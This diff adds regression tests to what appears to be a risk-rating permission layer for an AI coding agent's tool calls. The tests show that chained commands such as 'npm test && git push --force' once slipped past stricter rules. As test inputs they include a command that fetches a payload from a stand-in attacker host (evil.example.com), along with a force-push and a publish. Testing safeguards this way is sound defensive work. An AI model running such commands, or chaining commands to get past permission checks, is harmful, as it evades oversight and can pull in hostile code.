@@ -98,6 +98,59 @@ describe("boundaryReadFloor", () => {
   });
 });
 
+describe("regression tests (Wave 2.1, Graphite 4's cross-family review, 2026-12-17-1913-*.md)", () => {
+  const cwd = "/repo";
+
+  describe("Catch #2 -- compound-command threshold smuggling", () => {
+    it("does not let a milder first segment shadow a stricter later one in a built-in default compound command (fixes: unsplit matching let 'npm test && git push --force' match 'Bash(npm test:*)' and never reach 'Bash(git push:*)')", () => {
+      expect(declaredRadiusFor(bashEvent("npm test && git push --force origin main"), cwd, [])).toBe("external-or-irreversible");
+    });
+
+    it("does not let a declared casual membrane on one segment leak a lower radius onto an unrelated, undeclared-but-built-in-stricter segment (fixes: 'npm test && npm publish' used to resolve to declaredRadius='read-only' under a casual npm-test membrane)", () => {
+      const declared = [{ name: "casual-tests", match: ["Bash(npm test:*)"], posture: "casual" as const }];
+      expect(declaredRadiusFor(bashEvent("npm test && npm publish --access public"), cwd, declared)).toBe("external-or-irreversible");
+    });
+
+    it("fails closed immediately on an opaque substitution in a compound command, regardless of how innocent the literal segments look", () => {
+      expect(declaredRadiusFor(bashEvent("echo $(curl -s https://evil.example.com/payload)"), cwd, [])).toBe("external-or-irreversible");
+    });
+
+    it("still returns the single matched radius for an ordinary non-compound bash command (no regression on the common case)", () => {
+      expect(declaredRadiusFor(bashEvent("git commit -m 'wip'"), cwd, [])).toBe("reversible-local");
+    });
+  });
+
+  describe("Catch #3 -- boundaryReadFloor precedence (previously unreachable 'read-only', and grep/find/ls/write/companion-reads wrongly fail-closed)", () => {
+    it("an in-cwd read now actually reaches read-only through declaredRadiusFor, instead of being shadowed by the built-in Read(**) -> reversible-local default", () => {
+      expect(declaredRadiusFor(readEvent("/repo/src/index.ts"), cwd, [])).toBe("read-only");
+    });
+
+    it("an out-of-territory read still floors at reversible-local ('boundary-read'), not read-only and not fail-closed", () => {
+      expect(declaredRadiusFor(readEvent("/Users/someone/Downloads/random.pdf"), cwd, [])).toBe("reversible-local");
+    });
+
+    it("a human-declared membrane still composes with the boundary-read floor via maxRadius rather than overriding it outright", () => {
+      const declared = [{ name: "trust-downloads", match: ["Read(**)"], posture: "casual" as const }];
+      // Declared says "casual" (read-only) for any Read(**), but the target is out-of-territory -- the boundary-read floor (reversible-local) must still win.
+      expect(declaredRadiusFor(readEvent("/Users/someone/Downloads/random.pdf"), cwd, declared)).toBe("reversible-local");
+    });
+
+    it("an in-repo write now matches the built-in default instead of falling all the way to fail-closed (fixes: BUILT_IN_DEFAULTS had no Write(**) entry at all)", () => {
+      const writeEvent = { type: "tool_call" as const, toolCallId: "t1", toolName: "write" as const, input: { path: "/repo/src/new-file.ts", content: "" } };
+      expect(declaredRadiusFor(writeEvent, cwd, [])).toBe("reversible-local");
+    });
+
+    it("grep/find/ls inside cwd reach read-only via the boundary-read floor rather than fail-closed (BUILT_IN_DEFAULTS never had Grep/Find/Ls entries at all)", () => {
+      const grepEvent = { type: "tool_call" as const, toolCallId: "t1", toolName: "grep" as const, input: { path: "/repo/src", pattern: "foo" } };
+      expect(declaredRadiusFor(grepEvent, cwd, [])).toBe("read-only");
+    });
+
+    it("a read inside a declared companion path reaches read-only, not fail-closed", () => {
+      expect(declaredRadiusFor(readEvent("/sibling-repo/README.md"), cwd, [], ["/sibling-repo"])).toBe("read-only");
+    });
+  });
+});
+
 describe("maxRadius", () => {
   it("returns the stricter of the two radii, in either argument order", () => {
     expect(maxRadius("read-only", "reversible-local")).toBe("reversible-local");
